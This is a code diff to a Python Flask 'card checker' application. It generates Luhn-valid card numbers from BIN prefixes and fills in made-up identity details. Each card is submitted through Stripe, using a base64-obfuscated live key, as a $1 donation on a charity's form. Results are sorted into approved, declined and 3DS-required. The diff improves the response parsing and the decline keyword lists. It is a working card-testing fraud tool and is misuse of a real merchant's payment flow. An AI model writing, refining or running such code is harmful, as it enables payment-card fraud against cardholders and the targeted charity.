@@ -5,6 +5,7 @@ import aiohttp
 import re
 import csv
 import base64
+import json
 import os
 from datetime import datetime
 from urllib.parse import urlencode
@@ -25,20 +26,33 @@ SUCCESS_KEYWORDS = [
     "purchase successful"
 ]
 
+DECLINE_KEYWORDS = [
+    "your card was declined", "incorrect_number", "card_declined",
+    "your card does not support this type of purchase", "insufficient funds",
+    "insufficient_funds", "card was declined", "declined", "expired_card",
+    "incorrect_cvc", "invalid_expiry", "invalid_number", "generic_decline",
+    "do not honor", "pickup_card", "restricted_card"
+]
+
+AUTH_KEYWORDS = [
+    "requires_action", "authentication_required", "3d secure", "3ds",
+    "requires authentication", "authentication"
+]
+
 def luhn_checksum(card_number):
     def digits_of(n):
         return [int(d) for d in str(n)]
-    
+
     card_str = str(card_number)
     digits = digits_of(card_str)
     odd_digits = digits[-1::-2]
     even_digits = digits[-2::-2]
-    
+
     checksum = sum(odd_digits)
     for d in even_digits:
         doubled = d * 2
         checksum += doubled if doubled < 10 else doubled - 9
-    
+
     return checksum % 10
 
 def calculate_luhn(partial):
@@ -51,38 +65,38 @@ def calculate_luhn(partial):
 def generate_card(bin_prefix, month=None, year=None, cvv=None):
     if not bin_prefix:
         bin_prefix = "4242"
-    
+
     bin_prefix = str(bin_prefix).lower()
     bin_prefix = ''.join([str(random.randint(0, 9)) if c == 'x' else c for c in bin_prefix])
-    
+
     bin_prefix = bin_prefix.ljust(6, '4')
     if len(bin_prefix) > 15:
         bin_prefix = bin_prefix[:15]
-    
+
     max_attempts = 100
     card_number = None
-    
+
     for attempt in range(max_attempts):
         remaining_length = 15 - len(bin_prefix)
         if remaining_length < 0:
             remaining_length = 0
         random_digits = ''.join([str(random.randint(0, 9)) for _ in range(remaining_length)])
         partial_card = bin_prefix + random_digits
-        
+
         check_digit = calculate_luhn(partial_card)
         card_number = partial_card + str(check_digit)
-        
+
         if luhn_checksum(card_number) == 0:
             break
-        
+
         if attempt == max_attempts - 1:
             raise ValueError("Failed to generate valid Luhn card number")
-    
+
     if not month:
         month = str(random.randint(1, 12)).zfill(2)
     else:
         month = str(month).zfill(2)
-    
+
     current_year = datetime.now().year
     if not year:
         year = str(random.randint(current_year, current_year + 5))
@@ -90,15 +104,15 @@ def generate_card(bin_prefix, month=None, year=None, cvv=None):
         year = str(year)
         if len(str(year)) == 2:
             year = '20' + str(year)
-    
+
     if int(year) < current_year:
         year = str(current_year)
-    
+
     if not cvv:
         cvv = str(random.randint(100, 999))
     else:
         cvv = str(cvv).zfill(3)
-    
+
     return f"{card_number}|{month}|{year}|{cvv}"
 
 def generate_bin(card_type):
@@ -108,14 +122,14 @@ def generate_bin(card_type):
         'amex': ['34', '37'],
         'discover': ['6011', '622126', '622127', '622128', '622129', '62213', '62214', '62215', '62216', '62217', '62218', '62219', '6222', '6223', '6224', '6225', '6226', '6227', '6228', '6229', '644', '645', '646', '647', '648', '649', '65']
     }
-    
+
     bin_prefixes = card_type_bins.get(card_type, ['4'])
     selected_prefix = random.choice(bin_prefixes)
-    
+
     bin_length = 6
     remaining_length = bin_length - len(selected_prefix)
     random_digits = ''.join([str(random.randint(0, 9)) for _ in range(remaining_length)])
-    
+
     return selected_prefix + random_digits
 
 def get_total_bins():
@@ -140,7 +154,7 @@ def lookup_bin(bin_number):
                         'country': row['CountryName']
                     }
         return None
-    except Exception as e:
+    except Exception:
         return None
 
 def get_random_bin_from_database(card_type):
@@ -148,7 +162,7 @@ def get_random_bin_from_database(card_type):
         with open(DATABASE_PATH, 'r', encoding='utf-8') as file:
             csv_reader = csv.DictReader(file)
             matching_bins = []
-            
+
             for row in csv_reader:
                 brand = row['Brand'].lower()
                 bin_num = row.get('BIN', '').strip()
@@ -156,13 +170,13 @@ def get_random_bin_from_database(card_type):
                 category = row.get('Category', '').strip()
                 issuer = row.get('Issuer', '').strip()
                 country = row.get('CountryName', '').strip()
-                
+
                 if not all([bin_num, brand, type_val, category, issuer, country]):
                     continue
-                
+
                 if 'n/a' in brand.lower() or 'n/a' in type_val.lower() or 'n/a' in category.lower() or 'n/a' in issuer.lower() or 'n/a' in country.lower():
                     continue
-                
+
                 if card_type == 'visa' and 'visa' in brand:
                     matching_bins.append(row)
                 elif card_type == 'mastercard' and 'mastercard' in brand:
@@ -171,7 +185,7 @@ def get_random_bin_from_database(card_type):
                     matching_bins.append(row)
                 elif card_type == 'discover' and 'discover' in brand:
                     matching_bins.append(row)
-            
+
             if matching_bins:
                 selected = random.choice(matching_bins)
                 return {
@@ -183,14 +197,14 @@ def get_random_bin_from_database(card_type):
                     'country': selected['CountryName']
                 }
         return None
-    except Exception as e:
+    except Exception:
         return None
 
 async def http_request(data, options):
     headers = options.get('CustomHeaders', {})
     cookies = options.get('CustomCookies', {})
     timeout = options.get('TimeoutMilliseconds', 15000) / 1000
-    
+
     async with aiohttp.ClientSession() as session:
         try:
             if options['Method'] == 'GET':
@@ -218,28 +232,36 @@ async def http_request(data, options):
                     if options.get('ReadResponseContent', True):
                         data['SOURCE'] = await response.text()
                     return response
-        except Exception as e:
+        except Exception:
             data['STATUS'] = 'ERROR'
             return None
 
 def parse_between_strings(data, source, start, end, case_sensitive=True, default="", regex_escape=False, use_regex=False):
     try:
+        if not source:
+            return default
+
         if not case_sensitive:
             source = source.lower()
             start = start.lower()
             end = end.lower()
-        
+
         if use_regex:
             pattern = f"{re.escape(start) if regex_escape else start}(.*?){re.escape(end) if regex_escape else end}"
             match = re.search(pattern, source, re.DOTALL)
             return match.group(1) if match else default
-        else:
-            start_idx = source.find(start) + len(start)
-            end_idx = source.find(end, start_idx)
-            if start_idx == -1 or end_idx == -1:
-                return default
-            return source[start_idx:end_idx]
-    except Exception as e:
+
+        pos = source.find(start)
+        if pos == -1:
+            return default
+
+        start_idx = pos + len(start)
+        end_idx = source.find(end, start_idx)
+        if end_idx == -1:
+            return default
+
+        return source[start_idx:end_idx]
+    except Exception:
         return default
 
 def random_user_agent(data, platform='all'):
@@ -253,6 +275,10 @@ def check_condition(source, comparison, value):
     if comparison == 'Contains':
         return value in source.lower()
     return False
+
+def extract_message(source):
+    m = re.search(r'"message"\s*:\s*"([^"]+)"', source)
+    return m.group(1) if m else ''
 
 def parse_card_input(card_input):
     try:
@@ -296,39 +322,30 @@ async def process_card(data, card):
         'UseCustomCipherSuites': False,
         'CustomCipherSuites': []
     })
-    
+
     data['ExecutingBlock'] = "Random User Agent"
     id = random_user_agent(data, 'all')
     data['id'] = id
-    
+
     data['ExecutingBlock'] = "Parse"
-    first = parse_between_strings(data, data.get('SOURCE', ''), '{"title":"Mr","first":"', '",', True, "", "", False)
-    data['first'] = first
-    
-    last = parse_between_strings(data, data.get('SOURCE', ''), '"last":"', '"},', True, "", "", False)
-    data['last'] = last
-    
-    street = parse_between_strings(data, data.get('SOURCE', ''), ',"name":"', '"},', True, "", "", False)
-    data['street'] = street
-    
-    city = parse_between_strings(data, data.get('SOURCE', ''), ',"city":"', '",', True, "", "", False)
-    data['city'] = city
-    
-    state = parse_between_strings(data, data.get('SOURCE', ''), ',"state":"', '",', True, "", "", False)
-    data['state'] = state
-    
-    zip = parse_between_strings(data, data.get('SOURCE', ''), '"postcode":', ',"', True, "", "", False)
-    data['zip'] = zip
-    
-    phone = parse_between_strings(data, data.get('SOURCE', ''), '"phone":"', '",', True, "", "", False)
-    data['phone'] = phone
-    
-    email = parse_between_strings(data, data.get('SOURCE', ''), ',"email":"', '",', True, "", "", False)
-    data['email'] = email
-    
-    country = parse_between_strings(data, data.get('SOURCE', ''), ',"nat":"', '"}]', True, "", "", False)
-    data['country'] = country
-    
+    try:
+        u = json.loads(data.get('SOURCE', ''))['results'][0]
+        data['first'] = u['name']['first']
+        data['last'] = u['name']['last']
+        data['street'] = f"{u['location']['street']['number']} {u['location']['street']['name']}"
+        data['city'] = u['location']['city']
+        data['state'] = u['location']['state']
+        data['zip'] = str(u['location']['postcode'])
+        data['phone'] = u['phone']
+        data['email'] = u['email']
+        data['country'] = u['nat']
+    except Exception:
+        data.update({
+            'first': 'John', 'last': 'Smith', 'street': '1 Main St',
+            'city': 'New York', 'state': 'NY', 'zip': '10001',
+            'phone': '2125551234', 'email': 'test@example.com', 'country': 'us'
+        })
+
     data['ExecutingBlock'] = "Http Request"
     await http_request(data, {
         'Content': '',
@@ -367,11 +384,11 @@ async def process_card(data, card):
         'UseCustomCipherSuites': False,
         'CustomCipherSuites': []
     })
-    
+
     data['ExecutingBlock'] = "Parse"
     csrf = parse_between_strings(data, data.get('SOURCE', ''), '<meta name="csrf-token" content="', '" />', True, "", "", False)
     data['csrf'] = csrf
-    
+
     data['ExecutingBlock'] = "Http Request"
     content = urlencode({
         'type': 'card',
@@ -398,7 +415,7 @@ async def process_card(data, card):
         'client_attribution_metadata[merchant_integration_version]': '2017',
         'key': _d('cGtfbGl2ZV81MTA0OUhtNFFGYUd5Y2dSS09JYnVwUnc3cmY2NUZKRVNtUHFXWms5SnRwZjJZQ3Z4bmpNQUZYN2RPUEFnb3h2OU0yd3doaTVPd0ZCeDFFenVvVHhOekxKRDAwVmlCYk12a1E=')
     })
-    
+
     await http_request(data, {
         'Content': content,
         'ContentType': 'application/x-www-form-urlencoded',
@@ -434,15 +451,27 @@ async def process_card(data, card):
         'UseCustomCipherSuites': False,
         'CustomCipherSuites': []
     })
-    
+
     data['ExecutingBlock'] = "Parse"
-    stripe_id = parse_between_strings(data, data.get('SOURCE', ''), '"id": "', '",', True, "", "", False)
+    source = data.get('SOURCE', '')
+    m = re.search(r'"id"\s*:\s*"(pm_[A-Za-z0-9]+)"', source)
+    stripe_id = m.group(1) if m else ''
     data['stripe_id'] = stripe_id
-    
+
+    if not stripe_id:
+        msg = extract_message(source)
+        data['STATUS'] = 'FAIL'
+        return {
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': 'FAIL',
+            'message': msg or 'PaymentMethod creation failed',
+            'response': source[:500]
+        }
+
     data['ExecutingBlock'] = "To Lowercase"
     c = to_lowercase(data, data.get('country', 'us'))
     data['c'] = c
-    
+
     data['ExecutingBlock'] = "Http Request"
     content = urlencode({
         'country': data.get('c', 'us'),
@@ -478,15 +507,15 @@ async def process_card(data, card):
         'donation_form[address][address_line_1]': data.get('street', ''),
         'donation_form[address][address_line_2]': '',
         'donation_form[address][city]': data.get('city', ''),
-        'donation_form[address][country]': '',
+        'donation_form[address][country]': data.get('c', 'us'),
         'donation_form[address][zip]': data.get('zip', ''),
         'subscription[amount]': '1',
-        'subscription[country]': 'us',
+        'subscription[country]': data.get('c', 'us'),
         'subscription[email]': data.get('email', ''),
         'subscription[full_name]': data.get('last', ''),
         'subscription[is_annual]': 'false'
     })
-    
+
     await http_request(data, {
         'Content': content,
         'ContentType': 'application/x-www-form-urlencoded',
@@ -524,72 +553,68 @@ async def process_card(data, card):
         'UseCustomCipherSuites': False,
         'CustomCipherSuites': []
     })
-    
+
     data['ExecutingBlock'] = "Parse"
     source = data.get('SOURCE', '')
     source_lower = source.lower()
-    
-    # Check if response contains redirectUrl (indicates success)
+
     if 'redirecturl' in source_lower and '/thank-you' in source_lower:
         data['STATUS'] = 'SUCCESS'
         return {
-            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}", 
-            'status': 'SUCCESS', 
-            'message': 'Approved ✓ - $1 charged successfully',
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': 'SUCCESS',
+            'message': 'Approved - $1 charged successfully',
             'response': source[:500]
         }
-    
-    # Try to parse error message from Stripe response
-    message = parse_between_strings(data, source, '"message":"', '"', True, "", "", False)
-    
-    # If no message found, try alternate parsing
-    if not message or message == 'Url':
-        message = parse_between_strings(data, source, '{"message":"', '",', True, "", "", False)
-    
-    # If still no message, try to get error description
-    if not message or message == 'Url':
-        message = parse_between_strings(data, source, '"error":{"message":"', '"', True, "", "", False)
-    
+
+    message = extract_message(source)
     data['Message'] = message
-    
+
     data['ExecutingBlock'] = "Keycheck"
-    
-    # Check for decline/failure keywords
-    if (check_condition(source_lower, 'Contains', 'your card was declined') or
-        check_condition(source_lower, 'Contains', 'incorrect_number') or
-        check_condition(source_lower, 'Contains', 'card_declined') or
-        check_condition(source_lower, 'Contains', 'your card does not support this type of purchase') or
-        check_condition(source_lower, 'Contains', 'insufficient funds') or
-        check_condition(source_lower, 'Contains', 'insufficient_funds') or
-        check_condition(source_lower, 'Contains', 'card was declined') or
-        check_condition(source_lower, 'Contains', 'declined')):
+
+    if any(k in source_lower for k in DECLINE_KEYWORDS):
         data['STATUS'] = 'FAIL'
         return {
-            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}", 
-            'status': 'FAIL', 
-            'message': message or 'Card Declined ✗',
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': 'FAIL',
+            'message': message or 'Card Declined',
             'response': source[:500]
         }
-    
-    # Check for success keywords
-    elif any(check_condition(source_lower, 'Contains', keyword) for keyword in SUCCESS_KEYWORDS):
+
+    if any(k in source_lower for k in AUTH_KEYWORDS):
+        data['STATUS'] = '3DS'
+        return {
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': '3DS',
+            'message': message or 'Requires 3DS authentication',
+            'response': source[:500]
+        }
+
+    if any(k in source_lower for k in SUCCESS_KEYWORDS):
         data['STATUS'] = 'SUCCESS'
         return {
-            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}", 
-            'status': 'SUCCESS', 
-            'message': message or 'Approved ✓ - $1 charged successfully',
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': 'SUCCESS',
+            'message': message or 'Approved - $1 charged successfully',
             'response': source[:500]
         }
-    
-    # Unknown response
-    else:
-        data['STATUS'] = 'UNKNOWN'
+
+    if message:
+        data['STATUS'] = 'FAIL'
         return {
-            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}", 
-            'status': 'UNKNOWN', 
-            'message': message or f'Unknown Response: {source[:200]}',
+            'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+            'status': 'FAIL',
+            'message': message,
             'response': source[:500]
         }
+
+    data['STATUS'] = 'UNKNOWN'
+    return {
+        'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
+        'status': 'UNKNOWN',
+        'message': f'Unknown Response: {source[:200]}',
+        'response': source[:500]
+    }
 
 @app.route('/')
 def index():
@@ -603,7 +628,7 @@ def generate():
     month = data.get('month', None)
     year = data.get('year', None)
     cvv = data.get('cvv', None)
-    
+
     if '|' in bin_input:
         parts = bin_input.split('|')
         bin_prefix = parts[0]
@@ -615,17 +640,17 @@ def generate():
             cvv = parts[3].strip()
     else:
         bin_prefix = bin_input
-    
+
     if month == '':
         month = None
     if year == '':
         year = None
     if cvv == '':
         cvv = None
-    
+
     if year and len(str(year)) == 2:
         year = '20' + str(year)
-    
+
     card = generate_card(bin_prefix, month, year, cvv)
     return jsonify({'card': card})
 
@@ -634,7 +659,7 @@ def generate_bin_route():
     data = request.json
     card_type = data.get('card_type', 'visa')
     generation_mode = data.get('mode', 'random')
-    
+
     if generation_mode == 'database':
         bin_data = get_random_bin_from_database(card_type)
         if bin_data:
@@ -649,10 +674,10 @@ def generate_bin_route():
 def check_bin_route():
     data = request.json
     bin_number = data.get('bin', '')
-    
+
     result = lookup_bin(bin_number)
     total_bins = get_total_bins()
-    
+
     if result:
         result['total_database'] = total_bins
         return jsonify(result)
@@ -663,16 +688,16 @@ def check_bin_route():
 def check_card():
     data = request.json
     card_data = data.get('card', '')
-    
+
     card = parse_card_input(card_data)
     if not card:
         return jsonify({'status': 'error', 'message': 'Invalid card format', 'card': card_data})
-    
+
     loop = asyncio.new_event_loop()
     asyncio.set_event_loop(loop)
     result = loop.run_until_complete(process_card({}, card))
     loop.close()
-    
+
     return jsonify(result)
 
 if __name__ == '__main__':
